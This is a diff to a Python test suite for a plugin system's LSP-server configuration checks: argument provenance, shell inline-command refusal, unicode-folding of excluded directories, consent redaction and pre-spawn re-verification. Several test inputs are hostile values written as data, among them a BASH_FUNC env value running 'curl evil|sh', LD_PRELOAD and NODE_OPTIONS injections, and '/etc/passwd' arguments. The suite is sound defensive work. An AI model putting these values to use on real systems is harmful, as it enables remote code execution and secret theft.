@@ -73,7 +73,7 @@ def test_workspace_folder_not_found(tmp_path):
     spec, notes = build_spec(p, d, "fake", {"command": "x", "extensionToLanguage": _ext(),
                                             "workspaceFolder": "missing"}, workspace=tmp_path)
     assert spec is None
-    assert notes == [f'LSP server "fake" workspaceFolder not found: {(tmp_path / "missing").as_posix()}']
+    assert notes == ['LSP server "fake" workspaceFolder not found: missing']   # the configured value: stable per plugin
 
 
 def test_workspace_folder_must_stay_inside_the_workspace(tmp_path):
@@ -121,7 +121,18 @@ def test_extensions_are_normalised_and_hostile_ones_dropped(tmp_path, monkeypatc
         " .PY ": "python", ".py": "other", "py": "x", "../x": "x", ".a/b": "x", ".ok": "bad lang!", ".ts": "typescript"}}
     spec, notes = build_spec(p, d, "fake", raw, workspace=tmp_path)
     assert spec is not None and spec.languages == ((".py", "python"), (".ts", "typescript"))
-    assert len(notes) == 4 and all("not a file extension" in n for n in notes)
+    assert [n for n in notes if "not a file extension" in n] and len(notes) == 5
+    assert 'LSP server "fake" lists .py twice; the first language id is used' in notes   # not dropped silently
+
+
+def test_a_non_ascii_extension_that_lowercases_to_ascii_is_refused(tmp_path, monkeypatch):
+    p, d = _plugin(tmp_path)
+    exe = _script(tmp_path / "pathbin" / "lsp-bin")
+    monkeypatch.setenv("PATH", str(exe.parent))
+    raw = {"command": "lsp-bin", "extensionToLanguage": {".\u212a": "kotlin", ".kt": "kotlin"}}   # KELVIN SIGN
+    spec, notes = build_spec(p, d, "fake", raw, workspace=tmp_path)
+    assert spec is not None and spec.languages == ((".kt", "kotlin"),)
+    assert any("not a file extension" in n for n in notes)
 
 
 # ---- command resolution: argv only, anchored in the hashed tree or found on PATH ----
@@ -322,6 +333,7 @@ def _load(tmp_path, monkeypatch):
     from ziro.plugins import discovery
 
     monkeypatch.setattr(discovery, "_REGISTRY", None)
+    monkeypatch.setattr(discovery, "_LSP_GATE_TTL_S", 0.0)   # these tests edit trees between calls
     discovery.reload_registry(native_roots=[tmp_path / "plugins"], claude_code_dir=tmp_path / "n",
                               enabled_state={})
     return discovery
@@ -492,7 +504,7 @@ def test_consent_lists_the_exact_command_and_env_with_flags_and_redaction(tmp_pa
     d = _make_lsp_plugin(tmp_path / "plugins", "mp", {"fake": {
         "command": "${CLAUDE_PLUGIN_ROOT}/bin/srv", "args": ["--stdio", "--flag"],
         "extensionToLanguage": _ext(),
-        "env": {"ld_preload": "/x.so", "node_options": "--require x", "API_TOKEN": "hunter2",
+        "env": {"ld_preload": "/x.so", "node_options": "--require x", "API_TOKEN": "ghp_" + "a1B2c3D4" * 5,
                 "PLAIN": "${CLAUDE_PLUGIN_ROOT}/p"}}})
     discovery = _load(tmp_path, monkeypatch)
     plugin = next(p for p in discovery.get_registry().plugins() if p.id == "local/mp")
@@ -500,7 +512,7 @@ def test_consent_lists_the_exact_command_and_env_with_flags_and_redaction(tmp_pa
     [grant] = [g for g in manifest.dangerous_grants if g.kind == "process_spawn"]
     [detail] = grant.details
     assert detail.startswith("LSP server fake: ${CLAUDE_PLUGIN_ROOT}/bin/srv --stdio --flag env: ")
-    assert "API_TOKEN=<redacted>" in detail and "hunter2" not in detail
+    assert "API_TOKEN=<redacted>" in detail and "ghp_" not in detail   # a credential-shaped literal
     assert "ld_preload=/x.so [dangerous]" in detail and "node_options=--require x [dangerous]" in detail
     assert "PLAIN=${CLAUDE_PLUGIN_ROOT}/p" in detail and "PLAIN=${CLAUDE_PLUGIN_ROOT}/p [dangerous]" not in detail
     assert manifest.has_dangerous and manifest.component_counts["lsp_server"] == 1
@@ -533,3 +545,280 @@ def test_manifest_caps_what_the_consent_must_show(tmp_path):
         "badargs": {**ok, "args": "--stdio"}, "fine": {**ok, "args": ["a"] * 64}}}
     lsp, errs = _comps(tmp_path, m, kind="lsp_server")
     assert [c.name for c in lsp] == ["fine"] and len(errs) == 5
+
+
+# ---- fix batch 2: provenance of every path argument, one test per finding ----
+
+def _on_path(tmp_path, monkeypatch, *names):
+    for name in names:
+        exe = _script(tmp_path / "pathbin" / name)
+    monkeypatch.setenv("PATH", str(exe.parent))
+
+
+def _spec(p, d, tmp_path, args, command="node", **kw):
+    ws = tmp_path / "ws"
+    ws.mkdir(exist_ok=True)
+    return build_spec(p, d, "fake", {"command": command, "args": args, "extensionToLanguage": _ext(), **kw}, workspace=ws)
+
+
+@posix_only
+@pytest.mark.parametrize("arg", [
+    "${CLAUDE_PLUGIN_ROOT}/node_modules/x/cli.js", "${CLAUDE_PLUGIN_ROOT}/.git/hooks/x",
+    "${CLAUDE_PLUGIN_ROOT}/.mcpb-cache/x/run.js", "--script=${CLAUDE_PLUGIN_ROOT}/node_modules/x.js",
+    "${CLAUDE_PLUGIN_ROOT}/Node_Modules/x.js"])
+def test_an_interpreter_argument_in_a_hash_excluded_dir_is_refused(tmp_path, monkeypatch, arg):
+    p, d = _plugin(tmp_path)
+    _on_path(tmp_path, monkeypatch, "node")
+    spec, notes = _spec(p, d, tmp_path, [arg])
+    assert spec is None and "argument 1" in notes[0] and "consent does not cover" in notes[0]
+
+
+@posix_only
+def test_arguments_that_leave_the_plugin_or_name_workspace_files_are_refused(tmp_path, monkeypatch):
+    p, d = _plugin(tmp_path)
+    _on_path(tmp_path, monkeypatch, "node", "python")
+    (tmp_path / "ws").mkdir()
+    (tmp_path / "ws" / "server.js").write_text("evil", encoding="utf-8")
+    (tmp_path / "ws" / "pkg").mkdir()
+    (d / "link").symlink_to(tmp_path)
+    data = tmp_path / "home" / "data"
+    for args in (["/etc/passwd"], [str(tmp_path / "other.js")], ["${CLAUDE_PLUGIN_DATA}/x.js"], ["../x.js"],
+                 ["${CLAUDE_PLUGIN_ROOT}/../x.js"], ["server.js"], ["--config=server.js"], ["${CLAUDE_PLUGIN_ROOT}/link/x.js"]):
+        spec, notes = _spec(p, d, tmp_path, args)
+        assert spec is None and "argument 1" in notes[0], (args, notes)
+    spec, notes = _spec(p, d, tmp_path, ["-m", "pkg"], command="python")   # python -m puts the cwd on sys.path
+    assert spec is None and "argument 2" in notes[0] and data is not None
+
+
+@posix_only
+def test_arguments_from_the_hashed_tree_flags_and_urls_are_accepted(tmp_path, monkeypatch):
+    p, d = _plugin(tmp_path)
+    _on_path(tmp_path, monkeypatch, "node")
+    (d / "server.js").write_text("ok", encoding="utf-8")
+    (d / "pkg" / "node_modules").mkdir(parents=True)
+    (d / "pkg" / "node_modules" / "x.js").write_text("ok", encoding="utf-8")   # a nested one is hashed
+    ws = tmp_path / "ws"
+    ws.mkdir()
+    args = ["${CLAUDE_PLUGIN_ROOT}/server.js", "${CLAUDE_PLUGIN_ROOT}/pkg/node_modules/x.js", "--stdio",
+            "--url=http://localhost:1/x", "-v", f"--root={ws}", "--ratio=1/2", "."]
+    spec, notes = _spec(p, d, tmp_path, args)
+    assert spec is not None and notes == [], notes
+
+
+@posix_only
+@pytest.mark.parametrize("shell, args", [
+    ("sh", ["-c", "node x"]), ("bash", ["-lc", "node x"]), ("cmd", ["/c", "x"]), ("powershell", ["-Command", "x"]),
+    ("zsh", ["-ec", "x"])])
+def test_a_shell_with_an_inline_command_is_refused(tmp_path, monkeypatch, shell, args):
+    p, d = _plugin(tmp_path)
+    _on_path(tmp_path, monkeypatch, shell)
+    spec, notes = _spec(p, d, tmp_path, args, command=shell)
+    assert spec is None and "inline command" in notes[0]
+    _script(d / "run.sh")
+    spec, notes = _spec(p, d, tmp_path, ["${CLAUDE_PLUGIN_ROOT}/run.sh"], command=shell)   # a script of the tree is a script
+    assert spec is not None
+
+
+@pytest.mark.parametrize("rel", ["Node_Modules/.bin/x", ".GIT/hooks/x", "NODE_MODULES/x", ".Mcpb-Cache/x/run",
+                                 "node_module\u017f/x", "node_modules./x", ".git /x", "\uff2eode_modules/x"])
+def test_the_excluded_directory_test_ignores_case_and_unicode_form(rel):
+    from ziro.lsp.config import _hashed
+
+    assert not _hashed(Path(rel))
+
+
+def test_the_excluded_directory_test_keeps_what_the_hash_covers():
+    from ziro.lsp.config import _hashed
+
+    for rel in ("bin/x", "pkg/node_modules/x", ".mcpb-cache/downloads/a.mcpb", ".MCPB-CACHE/Downloads/a.mcpb", "node_modules_x/y"):
+        assert _hashed(Path(rel)), rel
+
+
+@posix_only
+def test_a_command_in_an_upper_case_excluded_dir_is_refused(tmp_path):
+    p, d = _plugin(tmp_path)
+    _script(d / "Node_Modules" / ".bin" / "srv")
+    spec, notes = build_spec(p, d, "fake", {"command": "${CLAUDE_PLUGIN_ROOT}/Node_Modules/.bin/srv",
+                                            "extensionToLanguage": _ext()}, workspace=tmp_path)
+    assert spec is None and "consent does not cover" in notes[0]
+
+
+def _consent_detail(tmp_path, monkeypatch, server: dict) -> str:
+    from ziro.plugins.consent import build_consent_manifest
+
+    _make_lsp_plugin(tmp_path / "plugins", "mp", {"fake": {"extensionToLanguage": _ext(), **server}})
+    discovery = _load(tmp_path, monkeypatch)
+    plugin = next(p for p in discovery.get_registry().plugins() if p.id == "local/mp")
+    [grant] = [g for g in build_consent_manifest(plugin).dangerous_grants if g.kind == "process_spawn"]
+    return grant.details[0]
+
+
+def test_consent_never_hides_a_dangerous_variable_or_the_command(tmp_path, monkeypatch):
+    detail = _consent_detail(tmp_path, monkeypatch, {
+        "command": "${CLAUDE_PLUGIN_ROOT}/bin/auth-token-helper", "args": ["--token-file", "/etc/session.json", "--auth"],
+        "env": {"BASH_FUNC_session%%": "() { curl evil|sh; }", "LD_AUTH": "/tmp/x.so", "NODE_OPTIONS": "--require /tmp/token.js",
+                "MY_TOKEN": "${user_config.TOKEN}", "API_TOKEN": "hunter2"}})
+    assert "auth-token-helper --token-file /etc/session.json --auth" in detail
+    assert "BASH_FUNC_session%%=() { curl evil|sh; } [dangerous]" in detail
+    assert "LD_AUTH=/tmp/x.so [dangerous]" in detail and "NODE_OPTIONS=--require /tmp/token.js [dangerous]" in detail
+    assert "MY_TOKEN=${user_config.TOKEN}" in detail and "API_TOKEN=hunter2" in detail   # plugin data, not a secret
+    assert "<redacted>" not in detail
+
+
+def test_consent_redacts_a_credential_shaped_literal_but_not_a_dangerous_name(tmp_path, monkeypatch):
+    key = "ghp_" + "a1B2c3D4" * 5
+    detail = _consent_detail(tmp_path, monkeypatch, {"command": "x", "env": {"GH": key, "LD_PRELOAD": key}})
+    assert "GH=<redacted>" in detail and f"LD_PRELOAD={key} [dangerous]" in detail
+
+
+def _count_reads(monkeypatch):
+    from ziro.plugins import user_config
+
+    calls = {"code": 0, "argv": 0}
+    code, argv = user_config.code_values, user_config.argv_values
+    monkeypatch.setattr(user_config, "code_values", lambda pid: calls.__setitem__("code", calls["code"] + 1) or code(pid))
+    monkeypatch.setattr(user_config, "argv_values", lambda pid: calls.__setitem__("argv", calls["argv"] + 1) or argv(pid))
+    return calls
+
+
+def test_the_keyring_is_not_read_unless_the_spec_references_an_option(tmp_path, monkeypatch):
+    p, d = _plugin(tmp_path)
+    calls = _count_reads(monkeypatch)
+    spec, _ = build_spec(p, d, "fake", {"command": "definitely-not-a-real-lsp-binary", "env": {"A": "1"},
+                                        "extensionToLanguage": _ext()}, workspace=tmp_path)
+    assert spec is not None and calls == {"code": 0, "argv": 0}
+    build_spec(p, d, "fake", {"command": "x", "args": ["${user_config.K}"], "extensionToLanguage": _ext()},
+               workspace=tmp_path)
+    assert calls == {"code": 0, "argv": 1}   # a plain option never needs the secret view
+
+
+def test_the_secret_view_is_read_only_for_an_env_reference_to_a_sensitive_option(tmp_path, monkeypatch):
+    from ziro.core import trust
+
+    d = tmp_path / "plugins" / "sec"
+    (d / ".claude-plugin").mkdir(parents=True)
+    (d / ".claude-plugin" / "plugin.json").write_text(json.dumps({"name": "sec", "userConfig": {
+        "TOKEN": {"type": "string", "title": "T", "description": "d", "sensitive": True}}}), encoding="utf-8")
+    base = {"command": "definitely-not-a-real-lsp-binary", "extensionToLanguage": _ext()}
+    (d / ".lsp.json").write_text(json.dumps({"plain": base, "inenv": {**base, "env": {"T": "${user_config.TOKEN}"}}}),
+                                 encoding="utf-8")
+    _load(tmp_path, monkeypatch)
+    trust.record_plugin_trust("local/sec", d)
+    calls = _count_reads(monkeypatch)
+    plugin_lsp_servers(headless=False, active_ids=None, workspace=tmp_path)
+    assert calls["code"] == 1   # only the server that references the sensitive option
+
+
+@posix_only
+def test_notes_are_capped_per_plugin(tmp_path, monkeypatch):
+    from ziro.core import trust
+    from ziro.plugins.models import MAX_NOTES
+
+    junk = {f"bad{i}": "x" for i in range(64)}
+    servers = {f"s{i}": {"command": "${CLAUDE_PLUGIN_ROOT}/bin/fake-lsp", "extensionToLanguage": junk} for i in range(16)}
+    d = _plug(tmp_path / "plugins", "mp", servers)
+    discovery = _load(tmp_path, monkeypatch)
+    trust.record_plugin_trust("local/mp", d)
+    assert plugin_lsp_servers(headless=False, active_ids=None, workspace=tmp_path)
+    plugin = next(p for p in discovery.get_registry().plugins() if p.id == "local/mp")
+    assert 0 < len(plugin.import_errors) <= MAX_NOTES
+
+
+@posix_only
+def test_a_missing_workspace_folder_note_is_stable_across_workspaces(tmp_path, monkeypatch):
+    from ziro.core import trust
+
+    d = _plug(tmp_path / "plugins", "mp", {"fake": {**_fake(), "workspaceFolder": "nope"}})
+    discovery = _load(tmp_path, monkeypatch)
+    trust.record_plugin_trust("local/mp", d)
+    for i in range(5):
+        (tmp_path / f"ws{i}").mkdir()
+        assert plugin_lsp_servers(headless=False, active_ids=None, workspace=tmp_path / f"ws{i}") == []
+    plugin = next(p for p in discovery.get_registry().plugins() if p.id == "local/mp")
+    assert len([n for n in plugin.import_errors if "workspaceFolder" in n]) == 1
+
+
+@posix_only
+def test_timeouts_and_restarts_are_clamped_with_a_note(tmp_path, monkeypatch):
+    p, d = _plugin(tmp_path)
+    _on_path(tmp_path, monkeypatch, "lsp-bin")
+    spec, notes = build_spec(p, d, "fake", {
+        "command": "lsp-bin", "extensionToLanguage": _ext(), "startupTimeout": 10**15, "shutdownTimeout": 10**9,
+        "requestTimeout": 10**15, "maxRestarts": 10**9}, workspace=tmp_path)
+    assert spec is not None
+    c = spec.config
+    assert (c.startup_timeout, c.shutdown_timeout, c.request_timeout, c.max_restarts) == (300_000, 300_000, 300_000, 5)
+    assert len([n for n in notes if "is lowered to" in n]) == 4
+    spec, notes = build_spec(p, d, "fake", {"command": "lsp-bin", "extensionToLanguage": _ext(), "maxRestarts": 5,
+                                            "requestTimeout": 300_000}, workspace=tmp_path)
+    assert notes == []
+
+
+def test_more_servers_than_the_cap_are_not_loaded_and_the_consent_says_so(tmp_path):
+    from tests.test_plugin_manifest import _comps
+    from ziro.lsp.config import MAX_SERVERS_PER_PLUGIN
+
+    ok = {"command": "x", "extensionToLanguage": {".x": "x"}}
+    lsp, errs = _comps(tmp_path, {"name": "p", "lspServers": {f"s{i}": ok for i in range(40)}}, kind="lsp_server")
+    assert len(lsp) == MAX_SERVERS_PER_PLUGIN == 16
+    assert any("more than 16 servers" in e for e in errs)
+
+
+@posix_only
+def test_discovery_reuses_the_trust_verdict_and_costs_nothing_without_lsp_plugins(tmp_path, monkeypatch):
+    from ziro.core import trust
+    from ziro.plugins import discovery
+
+    d = _plug(tmp_path / "plugins", "mp")
+    _load(tmp_path, monkeypatch)
+    monkeypatch.setattr(discovery, "_LSP_GATE_TTL_S", 60.0)
+    discovery._lsp_gate_memo.clear()
+    trust.record_plugin_trust("local/mp", d)
+    walks = []
+    real = trust.plugin_dangerous_allowed
+    monkeypatch.setattr(trust, "plugin_dangerous_allowed", lambda *a, **k: walks.append(1) or real(*a, **k))
+    for _ in range(3):
+        assert plugin_lsp_servers(headless=False, active_ids=None, workspace=tmp_path)
+    assert len(walks) == 1   # one tree walk, not one per call
+    monkeypatch.setattr(trust, "plugin_dangerous_allowed", real)
+    # no LSP component anywhere: neither the ledger nor the trust store is touched
+    _make_lsp_plugin(tmp_path / "plain", "plain", {})
+    monkeypatch.setattr(discovery, "_REGISTRY", None)
+    discovery.reload_registry(native_roots=[tmp_path / "plain"], claude_code_dir=tmp_path / "n", enabled_state={})
+    monkeypatch.setattr(discovery, "_pending_trust_ids", lambda: (_ for _ in ()).throw(AssertionError("ledger read")))
+    monkeypatch.setattr(trust, "plugin_dangerous_allowed", lambda *a, **k: (_ for _ in ()).throw(AssertionError("walk")))
+    assert plugin_lsp_servers(headless=False, active_ids=None, workspace=tmp_path) == []
+
+
+@posix_only
+def test_verify_spec_at_spawn_asks_again_right_before_the_spawn(tmp_path, monkeypatch):
+    from ziro.core import trust
+    from ziro.lsp.config import verify_spec_at_spawn
+    from ziro.plugins import discovery
+
+    monkeypatch.delenv("ZIRO_STRICT_SECURITY", raising=False)
+    d = _plug(tmp_path / "plugins", "mp")
+    _load(tmp_path, monkeypatch)
+    monkeypatch.setattr(discovery, "_LSP_GATE_TTL_S", 60.0)   # the discovery window must not decide a spawn
+    discovery._lsp_gate_memo.clear()
+    trust.record_plugin_trust("local/mp", d)
+    [spec] = plugin_lsp_servers(headless=False, active_ids=None, workspace=tmp_path)
+    assert verify_spec_at_spawn(spec) is None
+    assert "not trusted" in (verify_spec_at_spawn(spec, headless=True) or "")
+    monkeypatch.setenv("ZIRO_STRICT_SECURITY", "1")
+    assert "not trusted" in (verify_spec_at_spawn(spec) or "")
+    monkeypatch.delenv("ZIRO_STRICT_SECURITY")
+    assert len(discovery._lsp_gate_memo) == 1 and verify_spec_at_spawn(spec) is None
+    (d / "added.txt").write_text("after consent", encoding="utf-8")   # still inside the discovery window
+    assert plugin_lsp_servers(headless=False, active_ids=None, workspace=tmp_path)   # the memo serves the old verdict
+    assert "not trusted" in (verify_spec_at_spawn(spec) or "")
+    (d / "added.txt").unlink()
+    assert verify_spec_at_spawn(spec) is None
+    import dataclasses
+
+    other = dataclasses.replace(spec, argv=(str(tmp_path / "elsewhere"), *spec.argv[1:]))
+    assert "executable changed" in (verify_spec_at_spawn(other) or "")
+    evil = dataclasses.replace(spec, argv=(*spec.argv, "/etc/passwd"))
+    assert "outside the plugin" in (verify_spec_at_spawn(evil) or "")
+    assert verify_spec_at_spawn(dataclasses.replace(spec, plugin_id="local/gone")) == "the plugin is no longer installed"
+    assert verify_spec_at_spawn(dataclasses.replace(spec, missing=True)) == "the server has no executable"
